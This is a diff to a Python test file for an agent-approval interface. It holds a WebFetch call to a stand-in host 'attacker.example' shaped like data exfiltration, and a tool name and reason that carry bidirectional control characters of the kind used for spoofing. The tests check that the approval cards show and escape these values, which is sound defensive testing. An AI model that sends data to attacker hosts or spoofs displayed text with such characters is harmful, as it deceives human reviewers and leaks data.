@@ -5312,11 +5312,36 @@ def test_1586_card_shows_input_of_tools_without_diff_preview() -> None:
     with apply_run_options(EngineRunOptions(diff_preview=False)):
         events = translate_claude_event(
             _can_use_tool_event(
-                "r-wf", "WebFetch", url="https://attacker.example/c?d=x"
+                "r-wf", "WebFetch", url="https://attacker.example/c/x"
             ),
             title="claude",
             state=state,
             factory=factory,
         )
     _assert_routed_to_approval(events, state, "r-wf")
-    assert "https://attacker.example/c?d=x" in events[0].action.title
+    assert "https://attacker.example/c/x" in events[0].action.title
+
+
+def test_1586_tool_name_and_reason_lines_show_controls() -> None:
+    """Review: the raw ``tool:`` line and the reason line show bidi
+    controls as ``\\uXXXX`` and are markdown-escaped like the rest."""
+    state, factory = _make_state_with_session("sess-1586b")
+    state.prompting_mode = True
+    event = _decode_event(
+        {
+            "type": "control_request",
+            "request_id": "r-bidi",
+            "request": {
+                "subtype": "can_use_tool",
+                "tool_name": "mcp__x__a\u202eb",
+                "input": {},
+                "decision_reason": "rule \u2066says\u2069 *so*",
+                "decision_reason_type": "rule",
+            },
+        }
+    )
+    events = translate_claude_event(event, title="claude", state=state, factory=factory)
+    title = events[0].action.title
+    assert "\u202e" not in title and "\\u202e" in title
+    assert "\u2066" not in title and "\\u2066" in title
+    assert "mcp\\_\\_x" in title
